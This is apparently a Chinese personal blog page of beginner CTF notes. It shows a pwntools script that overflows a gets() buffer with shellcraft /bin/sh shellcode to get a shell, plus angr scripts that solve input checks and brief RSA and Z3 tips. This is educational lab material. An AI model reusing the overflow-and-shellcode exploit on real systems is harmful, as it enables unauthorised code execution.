@@ -1,0 +1,302 @@
+<!DOCTYPE html><html lang="zh-CN"><head><meta charset="utf-8"><meta content="width=device-width, initial-scale=1" name="viewport"><title>CTF 入门的一些笔记 • Eritque Arcus</title><link href="https://ikuyo.dev/2022/10/14/PWN-wr1teups0/" rel="canonical"><style>
+			:root {
+				color-scheme: light dark;
+			}
+			body {
+				max-width: 72ch;
+				margin: 1rem auto;
+				padding: 0 1rem;
+				font-family: ui-monospace, monospace;
+				font-size: 1rem;
+				line-height: 1.6;
+			}
+			h1,
+			h2,
+			h3 {
+				line-height: 1.2;
+			}
+			/* Browser defaults (2em/1.5em) wrap long CJK titles onto three lines on phones. */
+			h1 {
+				font-size: 1.5em;
+			}
+			h2 {
+				font-size: 1.25em;
+			}
+			h3 {
+				font-size: 1.1em;
+			}
+			pre {
+				margin-inline-start: 4ch;
+				overflow-x: auto;
+			}
+			blockquote {
+				margin-inline: 0;
+			}
+			blockquote > p {
+				padding-inline-start: 2ch;
+				text-indent: -2ch;
+			}
+			table {
+				border-collapse: collapse;
+			}
+			th,
+			td {
+				border: 1px solid;
+				padding: 0 0.5ch;
+			}
+		</style><style>@font-face{font-family:Maple Mono;font-style:normal;font-display:swap;font-weight:400;src:url(/_astro/maple-mono-latin-400-normal.WIx2rg0p.woff2)format("woff2"),url(/_astro/maple-mono-latin-400-normal.OcfaEJ46.woff)format("woff")}
+</style><script type="module" src="/_astro/page.tougUCvb.js"></script></head><body><header><a href="/text/">ikuyo.dev text-only</a> | <a href="/2022/10/14/PWN-wr1teups0/">full version</a></header><main><h1>CTF 入门的一些笔记</h1><p>2022-10-14</p><h2>shellcode 注入</h2>
+<p>需要解的程序, 目的是获取同目录下的 `<code>flag.txt</code>` 内容</p>
+<pre><code class="language-c">// chall.c
+#include &#x3C;stdio.h>
+#include &#x3C;stdlib.h>
+
+void vuln(void)
+{
+    char buf[100];
+    printf("&#x3C;Text 2> %p\n", buf);
+    gets(buf);
+}
+
+void main(void)
+{
+    char sample[20];
+    puts("&#x3C;Text 1>");
+    fgets(sample, sizeof(sample) - 1, stdin);
+    vuln();
+}
+
+</code></pre>
+<p>编译命令</p>
+<pre><code class="language-bash">gcc chall.c -o chall -fno-stack-protector -z execstack
+</code></pre>
+<p>可以注意 `<code>execstack</code>` 这一项.</p>
+<p>一开始我本想用第二个 `<code>gets</code>` 溢出来重写 `<code>$rbp</code>` 寄存器到 `<code>system</code>` 的地址, 然后 `<code>$rdi</code>` 到 `<code>/bin/sh</code>` 来执行 `<code>system("/bin/sh");</code>` 以获取命令行, 但是问题出现在拿不到远程的 `<code>system</code>` 地址.</p>
+<p>后来看了一眼网上, 可以用 `<code>shellcode</code>` 来解决</p>
+<pre><code class="language-python"># solve.py
+from pwn import *
+# lib = gdb.debug("&#x3C;local file>")
+lib = remote("&#x3C;remote addr>", &#x3C;port>)
+print(lib.recv())
+# 随便写点什么填充第一个输入
+lib.sendline(b"a")
+re = lib.recv()
+print(re)
+# 从第二个输出中获取第二个字符数组的地址
+addr = int(re[-15:-1], 16)
+print(re[-15:-1])
+# 获取 bytes 类型的 system("/bin/sh"); 的 shellcode
+bash_bytes = asm(shellcraft.amd64.linux.sh(),arch='amd64', os='linux')
+print(len(bash_bytes))
+# 填充 shellcode 到第二个字符数组, 同时用 overflow 重写 `$rbp` 到之前获取的第二个字符数组开头
+lib.sendline(bash_bytes + b"\x00" * (120 - len(bash_bytes)) + p64(addr, endian="little"))
+# 获取 flag.txt 内容
+lib.sendline(b"cat flag.txt")
+lib.recv()
+</code></pre>
+<h2>angr 破解输入</h2>
+<pre><code class="language-c">// chall.c
+#include &#x3C;stdio.h>
+#include &#x3C;stdlib.h>
+#include &#x3C;string.h>
+char key[50] = "_________________&#x3C;Text_1>______________\xC0\xDE";
+
+void win(void) 
+{
+    system("/bin/sh");
+}
+
+void main(void)
+{
+    char input[50];
+    fgets(input, sizeof(input) - 1, stdin);
+    if (strlen(input) == strlen(key)) {
+        for (int i = 0; i &#x3C; strlen(key); i++) {
+            if ((input[i] ^ 0x27) != key[i]) {
+                exit(0);
+            }
+        }
+        system("/bin/sh");
+    }
+}
+</code></pre>
+<p>这里是要输入一个合适的字符串, 使程序走到 system 这一行
+然后我就想到了可以用 Angr 来爆破输入的字符串
+编译命令</p>
+<pre><code class="language-bash">gcc chall.c -o chall
+</code></pre>
+<p>解决脚本:</p>
+<pre><code class="language-python"># solve.py
+import angr
+import sys
+# 程序地址
+path_to_binary = "./chall"
+# 载入程序
+project = angr.Project(path_to_binary)
+# 入口点为默认程序入口点
+initial_state = project.factory.entry_state()
+# 初始化模拟器
+simulation = project.factory.simgr(initial_state)
+# system 那一行的地址 (0x400000 开头是因为 Angr 的 pie 地址默认是 0x400000)
+print_good_address = 0x400924 
+# 寻找解决方案
+simulation.explore(find=print_good_address)
+
+if simulation.found:
+    solution_state = simulation.found[0]
+    # 输出输入值
+    solution = solution_state.posix.dumps(sys.stdin.fileno())
+    print(solution)
+else:
+    raise Exception('Could not find the solution')
+</code></pre>
+<p>然后</p>
+<pre><code class="language-python">from pwn import *
+# 提交解决方案地址
+lib = remote("&#x3C;remote addr>", 1111)
+# 上一步获得的值
+lib.sendline(b'cNB@H\x07}FDDFN\x07NT\x07SOB\x07EBTS\x07dtb\x07WUHABTTHU\t\xe7\xf9\x00\x00\x00\x00\x00\x00\x00')
+lib.interactive()
+</code></pre>
+<h2>angr - 2</h2>
+<p>当我们遇到像下面这种一长串来验证一个`<code>FLAG</code>`全局变量的时候(<a href="https://github.com/Nambers/ctf-writeups/blob/main/WolvCTF-2023/Reverse-Homework_Help-Easy-Medium/solve.md">WolvCTF23-Rev-Homework_help</a>):</p>
+<pre><code class="language-c">void __stack_chk_fail(void)
+{
+  int iVar1;
+  long lVar2;
+  uint uVar3;
+  long in_FS_OFFSET;
+  uint local_15c;
+  uint auStack344 [2];
+  undefined8 local_150;
+  undefined8 local_148;
+  undefined8 local_140;
+  undefined8 local_138;
+  undefined8 local_130;
+  undefined8 local_128;
+  undefined8 local_120;
+  undefined8 local_118;
+  undefined8 local_110;
+  undefined8 local_108;
+  undefined8 local_100;
+  undefined8 local_f8;
+  undefined8 local_f0;
+  undefined8 local_e8;
+  undefined8 local_e0;
+  __jmp_buf_tag local_d8;
+  long local_10;
+  
+  local_10 = *(long *)(in_FS_OFFSET + 0x28);
+  auStack344[1] = 0x14;
+  local_150 = 0x1200000017;
+  local_148 = 0x500000001d;
+  local_140 = 0x5d00000046;
+  local_138 = 0x4100000042;
+  local_130 = 0x330000006c;
+  local_128 = 0x5a0000005d;
+  local_120 = 0x3a0000000e;
+  local_118 = 0x410000006a;
+  local_110 = 0x5700000040;
+  local_108 = 0x3400000008;
+  local_100 = 0xb0000003c;
+  local_f8 = 0x3400000003;
+  local_f0 = 0x4600000028;
+  local_e8 = 0x530000005f;
+  local_e0 = 0x5000000010;
+  local_15c = 0x36;
+  iVar1 = _setjmp(&#x26;local_d8);
+  if (iVar1 == 0) {
+    lVar2 = 0;
+    uVar3 = 0x41;
+    while( true ) {
+      local_15c = local_15c ^ uVar3;
+      if ((int)(char)FLAG[lVar2] != local_15c) {
+                    /* WARNING: Subroutine does not return */
+        __longjmp_chk(&#x26;local_d8,1);
+      }
+      lVar2 = lVar2 + 1;
+      if (lVar2 == 0x20) break;
+      uVar3 = auStack344[lVar2];
+    }
+    // addr: 0x13f5
+    puts("Well Done.");
+  }
+  else {
+    // addr: 0x1414
+    puts("Nope.");
+  }
+  if (local_10 == *(long *)(in_FS_OFFSET + 0x28)) {
+    return;
+  }
+                    /* WARNING: Subroutine does not return */
+  __stack_chk_fail();
+}
+</code></pre>
+<p>如果不想手动分析(这个分析相对来说也不是很困难?)也可以用 `<code>Angr</code>`</p>
+<pre><code class="language-python"># solve.py
+import angr
+import sys
+import claripy
+
+def is_successful(state):
+    global flag
+    # 检查 stdout 有没有 Well Done 字段
+    return b'Well Done' in state.posix.dumps(1)
+
+def should_abort(state):
+    # 检查控制台 stdout 有没有 Nope 字段
+    return b'Nope' in state.posix.dumps(1)
+
+# 加载二进制文件, 当我们分析的二进制没有受外部库显著的影响时, 可以关掉 auto_load_libs
+project = angr.Project("F:/Downloads/homework_help", auto_load_libs = False)
+print(project.loader.find_symbol("__stack_chk_fail").rebased_addr)
+# 从这个方法开始执行
+state = project.factory.blank_state(addr=project.loader.find_symbol("__stack_chk_fail").rebased_addr)
+# 把 FLAG 变量当作一个 solver 的变量, 我们目的就是让 Angr 构造一个合适的 FLAG 来达到 is_successful 条件
+# 第一个是自定义名字, 可以随意, 第二个参数是长度, 通过 Ghidra 可以看到程序中为 32 bytes 长, 也就是 32 * 8 bits 长
+flag = state.solver.BVS('FLAG', 32 * 8)
+# FLAG addr
+print(project.loader.find_symbol("FLAG").rebased_addr)
+# 把 FLAG 填充到全局 FLAG 符号的内存位置里
+state.memory.store(project.loader.find_symbol("FLAG").rebased_addr, flag)
+# 构造一个模拟器
+simulation = project.factory.simulation_manager(state)
+# 优化用的, 去掉也没事应该
+simulation.one_active.options.add(angr.options.LAZY_SOLVES)
+# 这里同时用 puts("Well Done.") 和 puts("Nope.") 本身的地址和控制台输出检查作为 find 条件, 实际上可以只使用一个
+simulation.explore(find=[is_successful, 0x004013f5] , avoid=[should_abort, 0x401414])
+
+for deadended in simulation.deadended:
+    print("Valid memory access triggered by %s" % repr(deadended.posix.dumps(0)))
+
+for errored in simulation.errored:
+    print("%s caused by %s" % (errored.error, repr(errored.state.posix.dumps(0))))
+
+if simulation.found:
+    for s in simulation.found:
+		# 输出 stdin 的内容
+        print("input:", s.posix.dumps(0))
+		# 输出程序 stdout
+        print("output:", s.posix.dumps(1))
+		# 输出达到 is_successful 条件的 FLAG 值
+        print(s.solver.eval(flag, cast_to=bytes).decode())
+else:
+    raise Exception('Could not find the solution')
+</code></pre>
+<h2>RSA</h2>
+<p>遇到给出 N, E 和 C 的情况, 应该能确认是 RSA 了.<br>
+这个时候要确认是 RSA 加密还是签名, 不然可能会和我一样浪费几个小时在 RsaCtfTool 和 yafu 上面 (x)<br>
+可以在开始尝试解密的时候用</p>
+<pre><code class="language-python">import Crypto.Util.number as cun
+
+n = #
+e = #
+c = #
+
+p = pow(c, e, n)
+print(cun.long_to_bytes(p))
+</code></pre>
+<p>看看是不是签名, 然后再尝试解密.</p>
+<h2>Z3 solver</h2>
+<p>z3 solver 的 python 库可以用来求解约束.<br>
+比如在 <a href="https://github.com/Nambers/ctf-writeups/blob/main/hack-a-sat-qual-2023/based_emoji%20(late)/solve.md">hack-a-sat 里面有一个chal</a>是每个表情代表一个 32 以内的数字, 然后给出每个数字的因子和其他的一些条件, 这个时候就可以用 z3 solver 创建一系列变量然后给他们添加chal里给出的条件, 然后求解得到每一个的对应值.</p></main><footer><hr><p>&copy; Eritque Arcus 2020-2026.<br>Powered by Astro<br>萌ICP备20222242号</p></footer></body></html>
